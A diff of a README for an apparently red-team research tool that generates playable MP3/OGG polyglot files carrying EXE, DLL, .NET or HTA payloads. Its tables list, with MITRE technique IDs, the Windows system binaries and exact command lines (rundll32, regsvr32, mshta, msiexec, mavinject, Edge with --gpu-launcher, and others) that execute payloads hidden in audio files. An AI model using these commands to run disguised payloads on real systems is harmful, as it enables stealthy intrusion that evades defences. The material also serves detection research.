@@ -12,23 +12,28 @@
 - payload is delivered as polyglot audio file (e.g. playable mp3 file), a working proof of concept is provided plus implemented generator:
 
 ### execution of payloads delivered via audio files
-| execution example | polyglot format | proof of concept | command to generate example | reference |
-| --- | --- | --- | --- | --- |
-| `bash.exe -c "conhost.exe <file>.[mp3/ogg]"`| [[PoE](./docs/polyglots/poe.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] bash prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Bash/)] [[view details](./docs/bash.exe.md)] |
-| `conhost.exe <file>.[mp3/ogg]` | [[PoE](./docs/polyglots/poe.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] conhost prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Conhost/)] [[view details](./docs/conhost.exe.md)] |
-| `control.exe <file>.[mp3/ogg]` | [[PoD](./docs/polyglots/pod.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] control prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Control/)] [[view details](./docs/control.exe.md)] |
-| `forfiles.exe /p C:\Windows\System32 /m notepad.exe /c "conhost.exe <file>.[mp3/ogg]"` | [[PoE](./docs/polyglots/poe.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] forfiles prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Forfiles/)] [[view details](./docs/forfiles.exe.md)] |
-| `InstallUtil.exe /U <file>.[mp3/ogg]` | [[PoD](./docs/polyglots/pod.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] installutil prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Installutil/)] [[view details](./docs/installutil.exe.md)] |
-| `Mavinject.exe <PID> /INJECTRUNNING /U <file>.[mp3/ogg]` | [[PoD](./docs/polyglots/pod.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] mavinject prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Mavinject/)] [[view details](./docs/mavinject.exe.md)] |
-| `"C:\Program Files (x86)\Microsoft\Edge\Application\msedge[_proxy].exe" --disable-gpu-sandbox --gpu-launcher="<file>.[mp3/ogg]"` | [[PoE](./docs/polyglots/poe.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] msedge prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/msedge_proxy/)] [[view details](./docs/msedge.exe.md)] |
-| `"C:\Program Files (x86)\Microsoft\Edge\Application\136.0.3240.92\msedge.exe" --disable-gpu-sandbox --gpu-launcher="<file>.[mp3/ogg]"` | [[PoE](./docs/polyglots/poe.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] msedge prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Msedge/)] [[view details](./docs/msedge.exe.md)] |
-| `"C:\Program Files (x86)\Microsoft\Edge\Application\136.0.3240.92\msedgewebview2.exe" --no-sandbox --browser-subprocess-path="<file>.[mp3/ogg]"` | [[PoE](./docs/polyglots/poe.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] msedge prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/msedgewebview2/)] [[view details](./docs/msedge.exe.md)] |
-| `Mshta.exe <file>.[mp3/ogg]` | [[IoHTA](./docs/polyglots/iohta.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] mshta [prepend/append/split]` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Mshta/)] [[view details](./docs/mshta.exe.md)] [[T1218.005](https://attack.mitre.org/techniques/T1218/005/)] |
-| `Regsvr32.exe /s /n /i <file>.[mp3/ogg]` | [[PoD](./docs/polyglots/pod.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] regsvr32 prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/)] [[view details](./docs/regsvr32.exe.md)] |
-| `Rundll32.exe <file>.[mp3/ogg],DllInstall` | [[PoD](./docs/polyglots/pod.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] rundll32 prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Rundll32/)] [[view details](./docs/rundll32.exe.md)] |
-| `Wmic.exe process call create "<file>.[mp3/ogg]"` | [[PoE](./docs/polyglots/poe.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] wmic prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Wmic/)] [[view details](./docs/wmic.exe.md)] |
-| `Wt.exe <file>.[mp3/ogg]` | [[PoE](./docs/polyglots/poe.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] wt prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/wt/)] [[view details](./docs/wt.exe.md)] |
-| `rundll32.exe shell32.dll,Control_RunDLL <file>.[mp3/ogg]` | [[PoE](./docs/polyglots/pod.md)] | [[example](./io/)] | `./polyglotl.sh <file>.[mp3/ogg] shell32 prepend` | [[open lolbas db](https://lolbas-project.github.io/lolbas/Libraries/Shell32/)] [[view details](./docs/shell32.dll.md)] |
+| polygLOtL execution | mode | example generation | references |
+| --- | --- | --- | --- |
+| `rundll32.exe advpack.dll,RegisterOCX <path>.mp3` | [[DLL_CPP](./docs/plyglt_dll_cpp.md)] | `./polyglotl.sh <native_file> advpack` | [[Lib.Advpack](https://lolbas-project.github.io/lolbas/Libraries/Advpack/)] [[T1218.011](https://attack.mitre.org/techniques/T1218/011/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-advpack-prep-27c9d1ca.mp3)] |
+| `bash.exe -c "cmd.exe /c 'conhost.exe <path>.mp3'"` | [[EXE](./docs/plyglt_exe.md)] | `./polyglotl.sh <native_file> bash` | [[Bin.Bash](https://lolbas-project.github.io/lolbas/Binaries/Bash/)] [[T1202](https://attack.mitre.org/techniques/T1202/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-bash-prep-b140a619.mp3)] |
+| `cmd.exe /c "conhost.exe <path>.mp3"` | [[EXE](./docs/plyglt_exe.md)] | `./polyglotl.sh <native_file> cmd` | [[Bin.Cmd](https://lolbas-project.github.io/lolbas/Binaries/Cmd/)] [[T1202](https://attack.mitre.org/techniques/T1202/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-cmd-prep-b140a619.mp3)] |
+| `conhost.exe <path>.mp3` | [[EXE](./docs/plyglt_exe.md)] | `./polyglotl.sh <native_file> conhost` | [[Bin.Bash](https://lolbas-project.github.io/lolbas/Binaries/Conhost/)] [[T1202](https://attack.mitre.org/techniques/T1202/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-conhost-prep-b140a619.mp3)] |
+| `control.exe <path>.mp3` | [[DLL_CPP](./docs/plyglt_dll_cpp.md)] | `./polyglotl.sh <native_file> control` | [[Bin.Control](https://lolbas-project.github.io/lolbas/Binaries/Control/)] [[T1218.002](https://attack.mitre.org/techniques/T1218/002/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-control-prep-27c9d1ca.mp3)] |
+| `forfiles.exe /p C:\Windows\System32\ /m notepad.exe /c "cmd.exe /c conhost.exe <abs_path>.mp3"` | [[EXE](./docs/plyglt_exe.md)] | `./polyglotl.sh <native_file> forfiles` | [[Bin.Forfiles](https://lolbas-project.github.io/lolbas/Binaries/Forfiles/)] [[T1202](https://attack.mitre.org/techniques/T1202/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-forfiles-prep-b140a619.mp3)] |
+| `C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe <path>.mp3` `C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /U <path>.mp3` | [[DLL_DOTNET](./docs/plyglt_dll_dotnet.md)] | `./polyglotl.sh <native_file> installutil` | [[Bin.Installutil](https://lolbas-project.github.io/lolbas/Binaries/Installutil/)] [[T1218.004](https://attack.mitre.org/techniques/T1218/004/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-installutil-prep-6289e674.mp3)] |
+| `mavinject.exe <pid> /INJECTRUNNING <abs_path>.mp3` | [[DLL_CPP](./docs/plyglt_dll_cpp.md)] | `./polyglotl.sh <native_file> mavinject` | [[Bin.Mavinject](https://lolbas-project.github.io/lolbas/Binaries/Mavinject/)] [[T1218.013](https://attack.mitre.org/techniques/T1218/013/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-mavinject-prep-27c9d1ca.mp3)] |
+| `"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --disable-gpu-sandbox --gpu-launcher="<abs_path>.mp3"` | [[EXE](./docs/plyglt_exe.md)] | `./polyglotl.sh <native_file> msedge` | [[Bin.Msedge](https://lolbas-project.github.io/lolbas/Binaries/Msedge/)] [[T1218.015](https://attack.mitre.org/techniques/T1218/015/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-msedge-prep-b140a619.mp3)] |
+| `"C:\Program Files (x86)\Microsoft\Edge\Application\msedge_proxy.exe" --disable-gpu-sandbox --gpu-launcher="<abs_path>.mp3"` | [[EXE](./docs/plyglt_exe.md)] | `./polyglotl.sh <native_file> msedge_proxy` | [[Bin.msedge_proxy](https://lolbas-project.github.io/lolbas/Binaries/msedge_proxy/)] [[T1218.015](https://attack.mitre.org/techniques/T1218/015/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-msedge_proxy-prep-b140a619.mp3)] |
+| `"C:\Program Files (x86)\Microsoft\Edge\Application\136.0.3240.92\msedgewebview2.exe" --no-sandbox --browser-subprocess-path="<abs_path>.mp3"` | [[EXE](./docs/plyglt_exe.md)] | `./polyglotl.sh <native_file> msedgewebview2` | [[Bin.msedgewebview2](https://lolbas-project.github.io/lolbas/Binaries/msedgewebview2/)] [[T1218.015](https://attack.mitre.org/techniques/T1218/015/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-msedgewebview2-prep-b140a619.mp3)] |
+| `mshta.exe <abs_path>.mp3` | [[HTA](./docs/plyglt_hta.md)] | `./polyglotl.sh <native_file> mshta {prep,appd,splt}` | [[Bin.Mshta](https://lolbas-project.github.io/lolbas/Binaries/Mshta/)] [[T1218.005](https://attack.mitre.org/techniques/T1218/005/)] [[example 1](./io/generated/Sine30s.VBR_polygLOtL-mshta-prep-70e7027c.mp3)] [[example 2](./io/generated/Sine30s.VBR_polygLOtL-mshta-appd-9a5b6e37.mp3)] [[example 3](./io/generated/Sine30s.VBR_polygLOtL-mshta-splt-00045ec0.mp3)] |
+| `msiexec.exe /y <abs_path>.mp3` `msiexec.exe /z <abs_path>.mp3` | [[DLL_CPP](./docs/plyglt_dll_cpp.md)] | `./polyglotl.sh <native_file> msiexec` | [[Bin.Msiexec](https://lolbas-project.github.io/lolbas/Binaries/Msiexec/)] [[T1218.007](https://attack.mitre.org/techniques/T1218/007/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-msiexec-prep-27c9d1ca.mp3)] |
+| `odbcconf.exe /a {REGSVR <abs_path>.mp3}` | [[DLL_CPP](./docs/plyglt_dll_cpp.md)] | `./polyglotl.sh <native_file> odbcconf` | [[Bin.Odbcconf](https://lolbas-project.github.io/lolbas/Binaries/Odbcconf/)] [[T1218.008](https://attack.mitre.org/techniques/T1218/008/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-odbcconf-prep-27c9d1ca.mp3)] |
+| `C:\Windows\Microsoft.NET\Framework64\v4.0.30319\RegAsm.exe /U <path>.mp3` | [[DLL_DOTNET](./docs/plyglt_dll_dotnet.md)] | `./polyglotl.sh <native_file> regasm` | [[Bin.Regasm](https://lolbas-project.github.io/lolbas/Binaries/Regasm/)] [[T1218.009](https://attack.mitre.org/techniques/T1218/009/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-regasm-prep-6289e674.mp3)] |
+| `C:\Windows\Microsoft.NET\Framework64\v4.0.30319\RegSvcs.exe <path>.mp3` | [[DLL_DOTNET](./docs/plyglt_dll_dotnet.md)] | `./polyglotl.sh <native_file> regsvcs` | [[Bin.Regsvcs](https://lolbas-project.github.io/lolbas/Binaries/Regsvcs/)] [[T1218.009](https://attack.mitre.org/techniques/T1218/009/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-regsvcs-prep-6289e674.mp3)] |
+| `regsvr32.exe /s <path>.mp3` `regsvr32.exe /s /u <path>.mp3` `regsvr32.exe /s /n /i <path>.mp3` | [[DLL_CPP](./docs/plyglt_dll_cpp.md)] | `./polyglotl.sh <native_file> regsvr32` | [[Bin.Regsvr32](https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/)] [[T1218.010](https://attack.mitre.org/techniques/T1218/010/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-regsvr32-prep-27c9d1ca.mp3)] |
+| `rundll32.exe <path>.mp3,PerformAction` | [[DLL_CPP](./docs/plyglt_dll_cpp.md)] | `./polyglotl.sh <native_file> rundll32` | [[Bin.Rundll32](https://lolbas-project.github.io/lolbas/Binaries/Rundll32/)] [[T1218.011](https://attack.mitre.org/techniques/T1218/011/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-rundll32-prep-27c9d1ca.mp3)] |
+| `rundll32.exe shell32.dll,Control_RunDLL <abs_path>.mp3` | [[DLL_CPP](./docs/plyglt_dll_cpp.md)] | `./polyglotl.sh <native_file> shell32` | [[Lib.Shell32](https://lolbas-project.github.io/lolbas/Libraries/Shell32/)] [[T1218.011](https://attack.mitre.org/techniques/T1218/011/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-shell32-prep-27c9d1ca.mp3)] |
+| `Wt <abs_path>.mp3` | [[EXE](./docs/plyglt_exe.md)] | `./polyglotl.sh <native_file> wt` | [[Bin.Wt](https://lolbas-project.github.io/lolbas/Binaries/wt/)] [[T1202](https://attack.mitre.org/techniques/T1202/)] [[example](./io/generated/Sine30s.VBR_polygLOtL-wt-prep-b140a619.mp3)] |
 
 ### not applicable
 - not considered because:
@@ -60,7 +65,7 @@
 | `Fsutil.exe` | [N_A_SPECIFIC_PATH] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Fsutil/)] |
 | `Ftp.exe` | [N_A_MULTIPLE_STEPS] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Ftp/)] |
 | `Gpscript.exe` | [N_A_REGISTRY] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Gpscript/)] |
-| `Hh.exe` | [[view details](./docs/XXX_hh.exe.md)] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Hh/)] [[T1218.001](https://attack.mitre.org/techniques/T1218/001/)] |
+| `Hh.exe` | [N_A_GUI_INTERACTION] [[view details](./docs/XXX_hh.exe.md)] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Hh/)] [[T1218.001](https://attack.mitre.org/techniques/T1218/001/)] |
 | `Ie4uinit.exe` | [N_A_SPECIFIC_PATH] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Ie4uinit/)] |
 | `iediagcmd.exe` | [N_A_SPECIFIC_PATH] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Iediagcmd/)] |
 | `Ieexec.exe` | [N_A_WIN11] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Ieexec/)] |
@@ -98,6 +103,7 @@
 | `Wbemtest.exe` | [N_A_GUI_INTERACTION] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Wbemtest/)] |
 | `Winget.exe` | will execute yml | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Winget/)] |
 | `Wlrmdr.exe` | [N_A_PLAY_AUDIO] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Wlrmdr/)] |
+| `Wmic.exe` | [N_A_WIN11] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Wmic/)] |
 | `WorkFolders.exe` | [N_A_SPECIFIC_PATH] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/WorkFolders/)] |
 | `Wuauclt.exe` | [N_A_WIN11] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Wuauclt/)] |
 | `Xwizard.exe` | [N_A_REGISTRY] | [[open lolbas db](https://lolbas-project.github.io/lolbas/Binaries/Xwizard/)] |
@@ -113,12 +119,7 @@
 
 ### to be tested
 - Wurm drin:
-    - Regasm.exe https://lolbas-project.github.io/lolbas/Binaries/Regasm/ .NET-DLL Funktionen COM-export
-    - Regsvcs.exe https://lolbas-project.github.io/lolbas/Binaries/Regsvcs/ DLL muss vmtl signiert sein ("starker Name")
-    - TODO Advpack.dll https://lolbas-project.github.io/lolbas/Libraries/Advpack/ cpp DLL: RegisterOCX function
-    - TODO Mshtml.dll https://lolbas-project.github.io/lolbas/Libraries/Mshtml/
-    - Msiexec.exe https://lolbas-project.github.io/lolbas/Binaries/Msiexec/
-    - | `Odbcconf.exe` |  | [[open lolbas db](https://lolbas-project.githubio/lolbas/Binaries/Odbcconf/)] |
+    - DOES NOT WORK AT ALL..  Mshtml.dll https://lolbas-project.github.io/lolbas/Libraries/Mshtml/
 
 ## YARA rules
 
